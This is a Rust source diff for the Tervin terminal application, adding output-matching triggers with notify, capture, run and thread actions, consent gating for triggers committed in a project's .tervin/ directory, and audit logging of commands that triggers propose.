@@ -186,7 +186,9 @@ use block_engine::{
     BlockBuilder, BlockEvent, BlockFilter, BlockSummary, NestedKind, PaneIntegration,
 };
 use git_service::{DiffMode, FileDiff, RepoStatus};
-use rules_engine::{ActionContext, ActionKind, ApprovalOutcome, ApprovalRequest, Decision};
+use rules_engine::{
+    ActionContext, ActionKind, ApprovalOutcome, ApprovalRequest, Decision, RulesEngine,
+};
 use serde::{Deserialize, Serialize};
 use shell_integration::{HelpParsing, IntegrationStatus, Shell, ShellAliases};
 use std::path::{Path, PathBuf};
@@ -371,6 +373,10 @@ pub async fn pty_spawn(
             .and_then(|s| s.to_str())
             .map(String::from),
     );
+    // The trigger set in force at the moment this pane opened. Later edits reach it
+    // through `AppState::save_triggers`, which pushes the new set into every open pane
+    // rather than leaving each one with whatever was compiled when it started.
+    builder.set_triggers(Arc::clone(&state.triggers().compiled));
 
     state.panes.write().insert(
         pane_id.clone(),
@@ -612,9 +618,30 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                 let store = state.store.clone();
                 let app = app.clone();
                 let to_emit = block.clone();
+                // Taken here rather than inside the thread, so it happens in the
+                // ordering the events arrived in: every `TriggerFired` this Block will
+                // ever produce was pushed before this event, and taking on a thread
+                // could run after the next command's matches had started queueing.
+                let captures = state.captures.take(&block.id);
                 std::thread::spawn(move || {
-                    if let Err(e) = store.upsert_block(&block) {
-                        tracing::warn!("could not persist block {}: {e}", block.id);
+                    match store.upsert_block(&block) {
+                        Ok(()) => {
+                            // Before the emit, not after: the panel reads the
+                            // annotations when a Block appears, and a capture written a
+                            // moment later would need a second read nothing asks for.
+                            //
+                            // Only once the Block is actually in the database. An
+                            // annotation on one that is not there is refused by name
+                            // and by the foreign key, so the order is the feature.
+                            if let Some(captures) = captures {
+                                crate::trigger_capture::write(&store, &block.id, captures);
+                            }
+                        }
+                        Err(e) => {
+                            // The captures go with it. There is nothing to anchor them
+                            // to, and the Block itself is the thing that was lost.
+                            tracing::warn!("could not persist block {}: {e}", block.id);
+                        }
                     }
                     let _ = app.emit("block://finished", &to_emit);
                 });
@@ -772,8 +799,220 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                     }),
                 );
             }
+
+            BlockEvent::TriggerFired {
+                pane_id,
+                block_id,
+                trigger_id,
+                trigger_name,
+                line,
+                text,
+            } => {
+                // Both of the things a match needs from the trigger set are read from
+                // the set *in force now*, by id — a trigger the user deleted between
+                // the match and this line asks for nothing, which is the honest reading
+                // of a trigger that no longer exists. The same argument
+                // `PendingCaptures::observe` makes, and one lock rather than two.
+                let triggers = state.triggers();
+
+                // Capture first, because it is the one action with a deadline: the
+                // Block this match points at may finish on the very next event, and the
+                // note has to be queued before it does. Queueing is a lock and a push —
+                // nothing is written here, see `trigger_capture`.
+                state.captures.observe(
+                    &triggers.compiled,
+                    block_id.as_ref(),
+                    line,
+                    &trigger_id,
+                    &trigger_name,
+                    &text,
+                );
+
+                // Asked only when the trigger that matched came from the project's
+                // `.tervin/`. The answer is a comparison against a fingerprint of every
+                // file in that directory, and a match from a trigger the user wrote in
+                // Settings has no reason to pay for one — nor to be gated by an answer
+                // about somebody else's repository.
+                let project_consent = match triggers.compiled.trigger_by_id(&trigger_id) {
+                    Some(t) if t.source == block_engine::TriggerSource::Project => {
+                        state.project_consent()
+                    }
+                    _ => crate::state::Consent::Unasked,
+                };
+
+                // Emitted synchronously, unlike the store writes above: a match is a few
+                // hundred bytes the UI already has a rail for, and a thread per match
+                // would cost more than the match did.
+                let _ = app.emit(
+                    "trigger://fired",
+                    trigger_fired_payload(
+                        &triggers.compiled,
+                        project_consent,
+                        &pane_id,
+                        block_id.as_ref(),
+                        &trigger_id,
+                        &trigger_name,
+                        line,
+                        &text,
+                    ),
+                );
+            }
+
+            BlockEvent::TriggersSuppressed { pane_id, count } => {
+                // The cap being reached is a fact about this pane, so it travels with
+                // the pane rather than being logged where nobody will read it. The
+                // count is here for a surface that wants the number; the rail says one
+                // fixed sentence, because a notice per chunk carrying a different
+                // number is the same flood one layer up.
+                let _ = app.emit(
+                    "trigger://suppressed",
+                    serde_json::json!({ "paneId": pane_id.as_str(), "count": count }),
+                );
+            }
         }
     }
+}
+
+/// What the UI is told about one trigger matching one line.
+///
+/// What happens to this is the notify action, for a trigger that asked for one — see
+/// `notify` below; the capture queued beside it, for a
+/// trigger that asked for one; for a trigger naming `run`, the commands in `run`, put to
+/// Tervin Rules by `ui/src/lib/triggers.ts` and submitted at the pane's prompt only if a
+/// rule or a person allows them; and for one naming `start_thread`, a Thread started in
+/// the same file once this match's Block has finished, carrying that Block's output.
+/// **Nothing here has been run and nothing has been sent anywhere.** Highlight is not a
+/// separate mechanism: a capture *is* the mark, drawn on the Block's output where an
+/// annotation is drawn.
+///
+/// `run` and `startThread` are read from the set in force *now*, by id, which is the
+/// same lookup `PendingCaptures::observe` makes and for the same reason: a trigger the
+/// user deleted between the match and this call asks for nothing. Carried on the event
+/// rather than looked up by the renderer, because a second copy of the set there could
+/// disagree with the one that actually matched — in the direction of running a command,
+/// or attaching output, that the user had just removed.
+///
+/// `notify` says whether this trigger asked for the line in the notice rail, and is read
+/// the same way and for the same reason. It used to be nothing at all: the rail said one
+/// line for every match whatever the trigger asked for, which made `notify` a switch that
+/// changed nothing and let a committed `.tervin/` trigger put its author's name and a
+/// line of the reader's own output on screen without the directory's listing ever saying
+/// it would. It is *not* gated by `withheld`, because saying so runs nothing and sends
+/// nothing.
+///
+/// `attachOutput` travels with each `startThread` entry rather than being applied here,
+/// because the refusal it produces has to name the trigger that asked. Filtering the
+/// opted-out ones out on this side would leave the renderer unable to tell a trigger
+/// that asked and said no from one that never asked at all, and the difference is the
+/// whole of the consent question.
+///
+/// `blockId` and `line` are null together, and mean there is no Block to point at
+/// rather than that the match had no position. See [`BlockEvent::TriggerFired`].
+///
+/// A trigger out of `.tervin/` matched, and the two actions that leave the pane were
+/// not carried on the event because the directory it came from is not enabled.
+///
+/// `withheld` is null for every other match, including a project trigger that only
+/// reports: nothing was held back from those. When it is set, `run` and `startThread`
+/// are empty and the counts here say what would have been in them — the numbers rather
+/// than the command lines, so the renderer has something to say and nothing to submit.
+/// The lines themselves are in the `.tervin/` panel, beside the pattern that fires them
+/// and the one control that changes this answer.
+///
+/// Mirrored by `api.TriggerFired` in TypeScript, which is checked by nothing but this
+/// doc comment and the tests below — a renamed key here compiles.
+fn withheld_payload(
+    consent: &crate::state::Consent,
+    trigger: &block_engine::Trigger,
+) -> Option<serde_json::Value> {
+    let reason = match consent {
+        crate::state::Consent::Given { .. } => return None,
+        crate::state::Consent::Unasked => "unasked",
+        // Told apart from never having answered, because they read differently to
+        // somebody who has approved this directory once already and is watching a
+        // trigger they enabled stop working.
+        crate::state::Consent::Stale { .. } => "stale",
+    };
+    let run = trigger.run_commands().len();
+    let threads = trigger.thread_starts().len();
+    if run == 0 && threads == 0 {
+        return None;
+    }
+    Some(serde_json::json!({ "reason": reason, "run": run, "startThread": threads }))
+}
+
+/// Build the event one match produces.
+///
+/// `project_consent` gates the two actions that leave the pane, and only for a trigger
+/// marked as coming from `.tervin/`: a committed trigger arrives with `git clone` from
+/// somebody the user has not met, and the same argument that stops a committed workflow
+/// from running unasked stops this. It is read at *dispatch* rather than when the
+/// trigger was loaded, which is what makes a `git pull` that rewrites `triggers.toml`
+/// turn its command off without a restart — see `AppState::project_consent`.
+///
+/// Not read at all for a trigger the user wrote in Settings, whose actions have nothing
+/// to do with any project's directory.
+#[allow(
+    clippy::too_many_arguments,
+    reason = "every argument is one field of `BlockEvent::TriggerFired`, which the one \
+              caller has already destructured; a struct here would be that variant \
+              written a second time and kept in step by hand"
+)]
+fn trigger_fired_payload(
+    triggers: &block_engine::trigger::CompiledTriggers,
+    project_consent: crate::state::Consent,
+    pane_id: &PaneId,
+    block_id: Option<&BlockId>,
+    trigger_id: &str,
+    trigger_name: &str,
+    line: Option<u32>,
+    text: &str,
+) -> serde_json::Value {
+    let trigger = triggers.trigger_by_id(trigger_id);
+    let withheld = trigger
+        .filter(|t| t.source == block_engine::TriggerSource::Project)
+        .and_then(|t| withheld_payload(&project_consent, t));
+    // The whole of the gate: a withheld match carries no command and no prompt, so
+    // there is nothing for the renderer to put to Tervin Rules and nothing for it to
+    // attach. Emptying the lists rather than tagging them is deliberate — a flag the
+    // renderer had to remember to read would be one it could forget to.
+    let run: Vec<&str> = match withheld {
+        Some(_) => Vec::new(),
+        None => trigger.map(|t| t.run_commands()).unwrap_or_default(),
+    };
+    let start_thread: Vec<serde_json::Value> = match withheld {
+        Some(_) => Vec::new(),
+        None => trigger
+            .map(|t| t.thread_starts())
+            .unwrap_or_default()
+            .into_iter()
+            .map(|start| {
+                serde_json::json!({
+                    "prompt": start.prompt,
+                    "attachOutput": start.attach_output,
+                })
+            })
+            .collect(),
+    };
+
+    serde_json::json!({
+        "paneId": pane_id.as_str(),
+        "blockId": block_id.map(|id| id.as_str()),
+        "triggerId": trigger_id,
+        "triggerName": trigger_name,
+        "line": line,
+        "text": text,
+        // Read from the set in force for `run`'s reason, and *not* gated by
+        // `withheld`: saying so runs nothing and sends nothing, so a committed trigger
+        // that asked to say so says so under every answer about its directory. A
+        // trigger the user deleted mid-match asks for nothing, including this.
+        "notify": trigger.map(|t| t.notifies()).unwrap_or(false),
+        "run": run,
+        "startThread": start_thread,
+        // Present and null for the ordinary match, so the renderer branches on a value
+        // rather than on a key that may or may not be there.
+        "withheld": withheld,
+    })
 }
 
 /// What the UI is told when a pane's view of its shell changes.
@@ -1405,28 +1644,103 @@ pub struct EvaluationResult {
     pub expansion: Option<shell_integration::Expansion>,
 }
 
+/// What Tervin Rules makes of a command nobody has run yet.
+///
+/// `trigger` is the name of the trigger asking, when one is — a trigger fires from a
+/// line of output with nobody present, so "who is asking" is the whole of what makes
+/// the approval sheet answerable. A *name* rather than an actor string, deliberately:
+/// [`ActionContext::trigger`] composes the actor from it, so this boundary cannot be
+/// used to attribute a command to `claude-code` or to the user. `None` is the user,
+/// which is every other caller.
 #[tauri::command]
 pub async fn rules_evaluate(
     state: State<'_, Arc<AppState>>,
     command: String,
     cwd: Option<String>,
+    trigger: Option<String>,
 ) -> Result<EvaluationResult> {
     let cwd = cwd.unwrap_or_else(|| state.project_root().display().to_string());
-    let aliases = crate::aliases_snapshot();
-    let expansion = aliases.expand_command_line(&command);
+    Ok(evaluate_action(
+        &state.rules,
+        &state.store,
+        &crate::aliases_snapshot(),
+        &command,
+        &cwd,
+        trigger.as_deref(),
+    ))
+}
+
+/// The body of [`rules_evaluate`], with the three things it reads passed in.
+///
+/// Separated for the reason [`inspect_line`] is: the claim worth testing is what an
+/// unattended actor leaves behind in the audit, and neither the alias snapshot — which
+/// is process-wide — nor a window is any part of that.
+pub fn evaluate_action(
+    rules: &RulesEngine,
+    store: &block_engine::Store,
+    aliases: &ShellAliases,
+    command: &str,
+    cwd: &str,
+    trigger: Option<&str>,
+) -> EvaluationResult {
+    let expansion = aliases.expand_command_line(command);
     let effective = if expansion.changed() {
-        expansion.expanded.clone()
+        expansion.expanded.as_str()
     } else {
-        command.clone()
+        command
     };
 
-    let ctx = ActionContext::user(cwd);
-    let decision = state.rules.evaluate(&effective, ActionKind::Command, &ctx);
+    let ctx = match trigger {
+        Some(name) => ActionContext::trigger(name, cwd),
+        None => ActionContext::user(cwd),
+    };
+    let decision = rules.evaluate(effective, ActionKind::Command, &ctx);
 
-    Ok(EvaluationResult {
+    // Only for an actor that is not the user, and the asymmetry is the point rather
+    // than an omission. A person putting a command to the gate is present and can see
+    // the answer on screen; a trigger asks with nobody watching, so without a row here
+    // a command that Rules refused would leave no record that it was ever proposed.
+    // The same two rows `TervinArbiter` writes for an agent, and in the same words.
+    //
+    // Nothing is written for `RequireApproval`: the decision is still the user's at
+    // that point, and `rules_resolve` records it when they make it. A row saying
+    // "held" here would be Tervin recording a decision nobody had taken.
+    if trigger.is_some() {
+        let _ = store.append_audit(
+            None,
+            &ctx.actor,
+            effective,
+            "requested",
+            None,
+            Some("tervin"),
+            None,
+            None,
+            None,
+        );
+        let decided = match &decision {
+            Decision::Allow { reason, .. } => Some(("allowed", reason.clone())),
+            Decision::Deny { reason, .. } => Some(("denied", reason.clone())),
+            Decision::RequireApproval { .. } => None,
+        };
+        if let Some((verdict, reason)) = decided {
+            let _ = store.append_audit(
+                None,
+                "tervin",
+                effective,
+                "decided",
+                Some(verdict),
+                Some("tervin"),
+                None,
+                None,
+                Some(&reason),
+            );
+        }
+    }
+
+    EvaluationResult {
         decision,
         expansion: expansion.changed().then_some(expansion),
-    })
+    }
 }
 
 /// What Tervin Rules makes of a line that has been typed but not run.
@@ -4142,7 +4456,363 @@ pub fn set_project_root(state: State<'_, Arc<AppState>>, path: String) -> Result
         });
     }
 
+    // And a different `.tervin/triggers.toml`, or none. Kept on this thread because
+    // leaving the previous project's triggers matching in the new one for even a moment
+    // would be a trigger firing under an answer that was given about somewhere else.
+    // Reading is all it does, and it enables nothing: whether a project trigger's
+    // command may be dispatched is a separate question, asked when one fires.
+    state.reload_project_triggers();
+
     Ok(path.display().to_string())
+}
+
+// ============================================================ triggers
+//
+// Storage and a surface. What a saved set does is match: every open pane's
+// `BlockBuilder` scans against it, and a match arrives at the UI as `trigger://fired`
+// — which the notice rail shows.
+//
+// A trigger that names `capture` also leaves a note on the Block the match happened in,
+// which is what `crate::trigger_capture` does and where the mark on the matched line
+// comes from. It needs a Block: a pane that never opens one — `ssh build-server`, or a
+// pane with no shell integration — is matched and notified and has nothing to annotate,
+// because an annotation is a range of a Block's stored output and there is no such
+// output there.
+//
+// A trigger that names `run` has its command carried out on `trigger://fired`, and
+// nothing in this process runs it: `ui/src/lib/triggers.ts` puts the command to Tervin
+// Rules through `rules_evaluate` and submits it at the pane's prompt only if a rule or
+// a person allows it. That is where the gate is because that is where the bytes are
+// written — a second submitter here would make `steprunner.ts`'s header false, and its
+// header is the argument for there being exactly one.
+//
+// A trigger that names `start_thread` is carried the same way and for the same reason:
+// the prompt and its `attach_output` opt-in travel on `trigger://fired`, and nothing in
+// this process starts a Thread or reads a Block's output for one. `ui/src/lib/triggers.ts`
+// waits for the Block the match happened in to finish — the output does not exist until
+// then — reads it back through `block_output`, and starts the Thread with it attached.
+// Without the opt-in it starts nothing and says so: attaching output is the whole of
+// what that action is, and a trigger that did not ask for it did not ask for a smaller
+// version of it. `triggers_save` says only how many triggers are in force, never that
+// any of them did anything.
+//
+// ## Two sets, one of which the user did not write
+//
+// A project's `.tervin/triggers.toml` is compiled alongside the user's own — one
+// `RegexSet` pass answers for both — and marked `TriggerSource::Project` all the way
+// through. Highlight, notify and capture happen for a committed trigger exactly as they
+// do for a typed one, because none of them runs anything or sends anything.
+//
+// `run` and `start_thread` do not. They wait for the answer the `.tervin/` panel asks
+// for, read by `AppState::project_consent` at the moment a match is handled rather than
+// when the file was loaded — so a `git pull` that rewrites the file makes the answer
+// stale and turns them off without a restart. A held-back match still travels: the
+// event carries `withheld`, naming the reason and how many actions it covers, and never
+// the command line itself. Nothing here is a claim that a project trigger *ran*
+// anything; it is a claim that one matched.
+
+/// How many triggers may be stored, enabled or not.
+///
+/// Separate from `block_engine::trigger::MAX_TRIGGERS`, which is how many *enabled*
+/// ones compile at once and is the number the throughput in `PERFORMANCE.md` was
+/// measured against. A library of triggers that are mostly switched off costs nothing
+/// to match, so storing four times the compiled cap leaves room for one — and past
+/// that a request is no longer a person editing a settings panel.
+pub const MAX_STORED_TRIGGERS: usize = 4 * block_engine::trigger::MAX_TRIGGERS;
+
+/// Longest sample [`triggers_test`] scans, in bytes.
+///
+/// The command runs on the caller's thread rather than the blocking pool, because it
+/// opens nothing and starts nothing: it compiles one pattern and runs the same scanner
+/// a pane runs. This is what keeps that true. At the slowest throughput
+/// `benches/trigger_scan.rs` measured — 140 MiB/s, colour-heavy output where every
+/// line matches — 256 KiB is under 2 ms, well inside a frame; a pasted sample larger
+/// than that is a log file rather than the output someone copied out of a pane.
+const MAX_SAMPLE_BYTES: usize = 256 * 1024;
+
+/// The name a pattern under test is reported by.
+///
+/// [`block_engine::TriggerProblem::sentence`] opens with the trigger's name, and a
+/// pattern being tried out in a field does not have one yet — so it borrows a phrase
+/// that reads as one sentence: "This trigger did not compile and matches nothing: …".
+const PATTERN_UNDER_TEST: &str = "This trigger";
+
+/// The trigger set as stored, and how much of it is running.
+///
+/// Both, because they are different numbers and the difference is the honest part: a
+/// panel that listed six triggers while four were compiled would be describing a
+/// capability Tervin does not have.
+#[derive(Debug, Serialize)]
+pub struct TriggerSet {
+    /// Every trigger as stored, in the user's own order — including any that did not
+    /// compile. A save that dropped those would delete the text of the trigger the
+    /// user is in the middle of fixing.
+    pub triggers: Vec<block_engine::Trigger>,
+    /// The open project's own triggers, from `.tervin/triggers.toml`, as read.
+    ///
+    /// Beside the user's rather than mixed into them, and not editable here: they belong
+    /// to a file in a repository, and Tervin does not write `.tervin/` — a committed
+    /// file edited behind its author's back is a reviewable artefact with two authors.
+    /// Empty for the vast majority of projects.
+    pub project: Vec<block_engine::Trigger>,
+    /// What stands for the open project's `.tervin/`, which is what decides whether the
+    /// `run` and `start_thread` actions above are dispatched. Read fresh when one of
+    /// them fires, so this is what stood a moment ago rather than a promise.
+    pub project_consent: crate::state::Consent,
+    /// The enabled triggers that are not running, each with the sentence saying why.
+    /// Both sets: a project pattern that will not compile is reported here too, and the
+    /// `.tervin/` panel shows the same list.
+    pub problems: Vec<TriggerProblemView>,
+    /// How many are compiled and would be matched against output — the user's own and
+    /// the project's together, because they are one set and one `RegexSet` pass.
+    pub in_force: usize,
+    /// How many enabled triggers compile at once, so the panel can say so before the
+    /// user writes the fifty-first rather than after.
+    pub max_enabled: usize,
+    /// How many may be stored in total.
+    pub max_stored: usize,
+    /// Set when the stored value could not be read at all, carrying the reason. An
+    /// empty list means "you have no triggers"; this is what keeps it from also
+    /// meaning "your triggers could not be read".
+    pub unreadable: Option<String>,
+}
+
+/// One trigger that is not running, named and explained.
+///
+/// The sentence rather than the [`block_engine::TriggerTrouble`] it came from: every
+/// arm of that enum already has one written for a person, and a second wording
+/// assembled in TypeScript would be the same fact said twice and drifting.
+#[derive(Debug, Serialize)]
+pub struct TriggerProblemView {
+    pub id: String,
+    pub name: String,
+    pub sentence: String,
+}
+
+impl From<&block_engine::TriggerProblem> for TriggerProblemView {
+    fn from(problem: &block_engine::TriggerProblem) -> Self {
+        Self {
+            id: problem.id.clone(),
+            name: problem.name.clone(),
+            sentence: problem.sentence(),
+        }
+    }
+}
+
+/// Describe the running set beside the stored one.
+///
+/// The two are compiled from the same value — `AppState::new` compiles what it read,
+/// and [`triggers_save`] compiles what it wrote — so they agree by construction. The
+/// one way they can part is a database edited underneath a running Tervin, and the
+/// honest answer there is the set that is actually matching output, which is this one.
+fn trigger_set(
+    stored: Vec<block_engine::Trigger>,
+    unreadable: Option<String>,
+    active: &crate::state::ActiveTriggers,
+    project: Vec<block_engine::Trigger>,
+    project_consent: crate::state::Consent,
+) -> TriggerSet {
+    TriggerSet {
+        triggers: stored,
+        project,
+        project_consent,
+        problems: active
+            .problems
+            .iter()
+            .map(TriggerProblemView::from)
+            .collect(),
+        in_force: active.compiled.len(),
+        max_enabled: block_engine::trigger::MAX_TRIGGERS,
+        max_stored: MAX_STORED_TRIGGERS,
+        unreadable,
+    }
+}
+
+/// The user's own triggers, and which of them are running.
+#[tauri::command]
+pub async fn triggers_list(state: State<'_, Arc<AppState>>) -> Result<TriggerSet> {
+    let reading = Arc::clone(&state);
+    // A database read, and for the answer a walk of `.tervin/`, so off the UI thread.
+    let (stored, unreadable, consent) = blocking(move || {
+        let (stored, unreadable) = crate::state::read_triggers(&reading.store);
+        Ok((stored, unreadable, reading.project_consent()))
+    })
+    .await?;
+    let project = state.project_triggers();
+    Ok(trigger_set(
+        stored,
+        unreadable,
+        &state.triggers(),
+        project.as_ref().clone(),
+        consent,
+    ))
+}
+
+/// Why a whole trigger set is refused, or `None` if it can be stored.
+///
+/// These are the faults that cannot be reported per trigger, because the report *is*
+/// per trigger and is made by id and by name: a duplicate id makes two rows into one
+/// row, and a nameless trigger has nothing for a sentence to name it by. Everything
+/// else — a pattern that does not compile, a pattern too long, a set past the compiled
+/// cap — is a problem on one trigger and leaves the others running.
+///
+/// Public because it is the whole of what [`triggers_save`] refuses, and a refusal that
+/// is only reachable through a `State` is a refusal no test can put a case to.
+pub fn trigger_set_refusal(triggers: &[block_engine::Trigger]) -> Option<CommandError> {
+    if triggers.len() > MAX_STORED_TRIGGERS {
+        return Some(CommandError::new(
+            "too_many_triggers",
+            format!(
+                "Tervin stores up to {MAX_STORED_TRIGGERS} triggers and this set has {}. \
+                 Nothing was saved.",
+                triggers.len()
+            ),
+        ));
+    }
+    if let Some(unnamed) = triggers.iter().position(|t| t.name.trim().is_empty()) {
+        return Some(CommandError::new(
+            "unnamed_trigger",
+            format!(
+                "Trigger {} has no name, and a trigger is reported by its name wherever it \
+                 fires. Nothing was saved.",
+                unnamed + 1
+            ),
+        ));
+    }
+    let mut seen = std::collections::HashSet::new();
+    if let Some(duplicate) = triggers.iter().find(|t| !seen.insert(t.id.as_str())) {
+        return Some(CommandError::new(
+            "duplicate_trigger",
+            format!(
+                "Two triggers share the id `{}`, so editing one would edit both. Nothing \
+                 was saved.",
+                duplicate.id
+            ),
+        ));
+    }
+    // Provenance, and it is the one refusal here with a consequence beyond the panel.
+    // `TriggerSource` is what says whether a trigger was written on this machine or
+    // arrived with a `git clone`, and that is the question consent to a `.tervin/` is
+    // asked about. Storing a trigger labelled `project` in the user's own set would
+    // launder the answer — so it is refused rather than relabelled, because rewriting a
+    // field to make a save succeed is how a provenance mark stops meaning anything.
+    if let Some(borrowed) = triggers
+        .iter()
+        .find(|t| t.source != block_engine::TriggerSource::Global)
+    {
+        return Some(CommandError::new(
+            "not_a_global_trigger",
+            format!(
+                "`{}` is marked as coming from the project's .tervin/, which is a set \
+                 Tervin reads from the project rather than one it stores here. Nothing \
+                 was saved.",
+                borrowed.name
+            ),
+        ));
+    }
+    None
+}
+
+/// Replace the trigger set: store it, compile it, and put the result in force.
+///
+/// A pattern that does not compile does **not** refuse the save. It is stored with the
+/// rest, reported by name, and matches nothing — because a broken pattern is what a
+/// pattern looks like halfway through being typed, and refusing the save would either
+/// throw the user's text away or leave them unable to save the four triggers that are
+/// fine because the fifth is not. The triggers that did compile, including the ones
+/// that were already running, go on running.
+///
+/// The store write and the swap are [`AppState::save_triggers`], in that order, so a
+/// write that failed leaves the previously compiled set in force.
+#[tauri::command]
+pub async fn triggers_save(
+    state: State<'_, Arc<AppState>>,
+    triggers: Vec<block_engine::Trigger>,
+) -> Result<TriggerSet> {
+    if let Some(refusal) = trigger_set_refusal(&triggers) {
+        return Err(refusal);
+    }
+
+    // On the blocking pool for the SQLite write, which is the only slow part; the
+    // compile that follows it is microseconds and holds the trigger lock for the swap
+    // alone.
+    let saving = Arc::clone(&state);
+    let stored = triggers.clone();
+    let (active, consent) = blocking(move || {
+        let active = saving.save_triggers(&stored).map_err(CommandError::from)?;
+        Ok((active, saving.project_consent()))
+    })
+    .await?;
+
+    let project = state.project_triggers();
+    Ok(trigger_set(
+        triggers,
+        None,
+        &active,
+        project.as_ref().clone(),
+        consent,
+    ))
+}
+
+/// What one pattern matches in a sample of output, with nothing behind it.
+///
+/// No pane, no filesystem, no process: the pattern is compiled, the sample is fed to
+/// the same [`block_engine::TriggerScanner`] a pane's output goes through, and the
+/// hits come back with the line numbers and spans that scanner produces. Testing
+/// against a second implementation of the matching would be testing the wrong thing —
+/// the question the panel asks is what this trigger *would* do.
+#[derive(Debug, Serialize)]
+pub struct TriggerTest {
+    /// Why the pattern was not compiled, when it was not. Empty `matches` means the
+    /// same thing for a pattern that compiled and found nothing, which is why the
+    /// reason is a field of its own rather than an absence to be inferred.
+    pub problem: Option<String>,
+    /// Every match, in the order the scanner found them.
+    pub matches: Vec<block_engine::TriggerHit>,
+    /// Matches found and not reported, because the sample produced more than a pane is
+    /// allowed to report in a second. A sample that hits this is a pattern that will
+    /// hit it against real output too, which is worth seeing here rather than later.
+    pub suppressed: u32,
+    /// The sample was longer than [`MAX_SAMPLE_BYTES`] and only its head was scanned.
+    pub sample_truncated: bool,
+}
+
+/// Try a pattern against pasted output without attaching it to anything.
+#[tauri::command]
+pub fn triggers_test(pattern: String, sample: String) -> TriggerTest {
+    let trigger = block_engine::Trigger::new(PATTERN_UNDER_TEST, pattern);
+    let (compiled, problems) = block_engine::CompiledTriggers::compile(&[trigger]);
+    if let Some(problem) = problems.first() {
+        return TriggerTest {
+            problem: Some(problem.sentence()),
+            matches: Vec::new(),
+            suppressed: 0,
+            sample_truncated: false,
+        };
+    }
+
+    // Cut on a character boundary: the sample is text the user pasted, and a hit's
+    // `text` is measured in bytes of it — a half character at the end would put a
+    // replacement character in a span the panel highlights.
+    let mut end = sample.len().min(MAX_SAMPLE_BYTES);
+    while end > 0 && !sample.is_char_boundary(end) {
+        end -= 1;
+    }
+    let head = &sample[..end];
+
+    let mut scanner = block_engine::TriggerScanner::new();
+    let mut fired = scanner.feed(&compiled, head.as_bytes());
+    // Output does not have to end in a newline and a pasted sample usually does not.
+    let tail = scanner.finish(&compiled);
+    fired.hits.extend(tail.hits);
+    fired.suppressed += tail.suppressed;
+
+    TriggerTest {
+        problem: None,
+        matches: fired.hits,
+        suppressed: fired.suppressed,
+        sample_truncated: end < sample.len(),
+    }
 }
 
 // ============================================================ the project's .tervin/
@@ -4177,10 +4847,36 @@ pub struct WorkspaceEntry {
     /// Empty only for a member that carries no commands at all, which is a layout: it
     /// arranges panes and starts nothing. A notebook's cells are here like a workflow's
     /// steps, because they are the same thing — a line that will reach a prompt.
+    ///
+    /// Empty for a `triggers.toml` too, and that is not the same as holding no command
+    /// lines: a trigger's are in `triggers` below, where the pattern that fires them is.
     pub commands: Vec<WorkspaceCommand>,
+    /// What a `triggers.toml` holds. Empty for every other member.
+    pub triggers: Vec<WorkspaceTrigger>,
     /// How many panes a launch configuration would open. `None` for everything else.
     pub panes: Option<usize>,
     pub bytes: u64,
+}
+
+/// One trigger the project committed, as the listing shows it.
+///
+/// Not folded into [`WorkspaceCommand`], because a trigger is not a command line
+/// somebody will choose to run: it is a pattern, and a list of things that happen when
+/// output matches it — three of which run nothing, one of which is a command, and one of
+/// which is a prompt that can carry the matched command's output to a provider. A row
+/// that showed only the command would hide the last of those, which is the one the
+/// project's reader has most reason to see.
+#[derive(Debug, Serialize)]
+pub struct WorkspaceTrigger {
+    pub name: String,
+    /// The regular expression, unrendered. It is what decides *when* everything below
+    /// happens, so it is shown beside them rather than summarised.
+    pub pattern: String,
+    /// False for a trigger the file itself switched off. Listed, and matching nothing.
+    pub enabled: bool,
+    /// Every action, in full: the command line a `run` names and the prompt a
+    /// `start_thread` names, with its `attach_output` as written.
+    pub actions: Vec<block_engine::TriggerAction>,
 }
 
 /// A file in `.tervin/` that could not be used, and the sentence saying why.
@@ -4213,6 +4909,15 @@ pub struct WorkspaceDirectory {
     /// "12 commands across 4 workflows" is answerable and "some workflows" is not.
     pub command_count: usize,
     pub consent: crate::state::Consent,
+    /// The project's own triggers that are enabled and not running, each with the
+    /// sentence saying why.
+    ///
+    /// Here rather than on the notice rail, which is where the same report for the
+    /// user's own triggers goes. A pattern in `.tervin/` that does not compile is the
+    /// mistake of whoever committed it, and the person who would read the rail has just
+    /// cloned their repository — the argument `WorkspaceDirectory.tsx` makes for being a
+    /// panel somebody opens rather than a dialog that opens itself.
+    pub trigger_problems: Vec<TriggerProblemView>,
     /// The fingerprint the listing was read at, handed back with an answer so the
     /// answer cannot land on bytes that arrived after it was read. See
     /// [`workspace_dir_consent`].
@@ -4220,7 +4925,16 @@ pub struct WorkspaceDirectory {
 }
 
 /// Read `.tervin/` and pair it with the answer that stands for this project.
-fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirectory {
+///
+/// `active` is the trigger set actually matching output, which is where the project's
+/// own triggers land once they are compiled. It is read rather than recompiled here for
+/// the reason `trigger_set` gives: a panel that compiled the file a second time to find
+/// out what is wrong with it could disagree with the set that is running.
+fn workspace_view(
+    store: &block_engine::Store,
+    root: &Path,
+    active: &crate::state::ActiveTriggers,
+) -> WorkspaceDirectory {
     let found = block_engine::workspace_dir::discover(root);
     let consent = crate::state::read_consent(store, root, &found.digest);
     let relative = |path: &Path| {
@@ -4238,6 +4952,7 @@ fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirector
             .entries
             .iter()
             .map(|e| {
+                let mut triggers = Vec::new();
                 let (description, commands, panes) = match &e.document {
                     block_engine::Document::Workflow(w) => (
                         w.description.clone(),
@@ -4274,6 +4989,27 @@ fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirector
                             .collect(),
                         None,
                     ),
+                    // Every trigger in the file, with its pattern and its actions
+                    // unrendered. The same argument as a notebook's cells, one step
+                    // further along: a committed trigger's command line reaches a prompt
+                    // without anybody choosing it that time, so the question of what it
+                    // is and what fires it is the question this panel exists to ask.
+                    block_engine::Document::Triggers(ts) => {
+                        triggers = ts
+                            .iter()
+                            .enumerate()
+                            .map(|(i, t)| {
+                                let trigger = t.to_trigger(i);
+                                WorkspaceTrigger {
+                                    name: trigger.name,
+                                    pattern: trigger.pattern,
+                                    enabled: trigger.enabled,
+                                    actions: trigger.actions,
+                                }
+                            })
+                            .collect();
+                        (None, Vec::new(), None)
+                    }
                 };
                 WorkspaceEntry {
                     path: relative(&e.path),
@@ -4281,6 +5017,7 @@ fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirector
                     name: e.name.clone(),
                     description,
                     commands,
+                    triggers,
